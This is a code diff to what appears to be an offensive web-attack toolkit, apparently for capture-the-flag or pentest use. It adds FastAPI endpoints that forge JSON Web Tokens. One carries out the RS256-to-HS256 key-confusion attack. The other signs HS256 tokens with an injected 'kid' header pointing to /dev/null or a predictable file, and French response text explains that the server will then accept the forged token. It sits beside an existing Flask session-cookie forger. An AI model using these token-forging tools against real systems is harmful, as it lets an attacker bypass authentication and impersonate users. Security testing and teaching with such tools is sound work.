@@ -83,3 +83,33 @@ def flask_forge(body: FlaskForgeBody):
     return {"cookie": cookie,
             "verdict": "Mets cette valeur dans le cookie « session » de ton navigateur (ou -b "
                        "\"session=...\" avec curl)."}
+
+
+class JwtConfusionBody(BaseModel):
+    payload: dict
+    public_key: str
+
+
+@router.post("/jwt/confusion-rs-hs")
+def jwt_confusion(body: JwtConfusionBody):
+    """RS256 -> HS256 : signe un JWT en HS256 avec la clé publique RSA."""
+    return web_tokens.jwt_confusion_rs_to_hs(body.payload, body.public_key)
+
+
+class JwtForgeHs256Body(BaseModel):
+    payload: dict
+    secret: str = ""
+    kid: str | None = None
+
+
+@router.post("/jwt/forge-hs256")
+def jwt_forge_hs256(body: JwtForgeHs256Body):
+    """Signe un JWT en HS256 avec une clé choisie + un kid injecté
+    (ex: kid pointant vers un fichier au contenu connu, ou /dev/null -> clé
+    vide)."""
+    extra = {"kid": body.kid} if body.kid else None
+    token = web_tokens.jwt_sign_hs256(body.payload, body.secret.encode(), extra)
+    return {"token": token,
+            "verdict": "Si le serveur résout le kid vers une valeur que tu connais (fichier au "
+                       "contenu prévisible, /dev/null = clé vide, ou injection renvoyant une valeur "
+                       "choisie), signe avec cette valeur et il acceptera le token."}
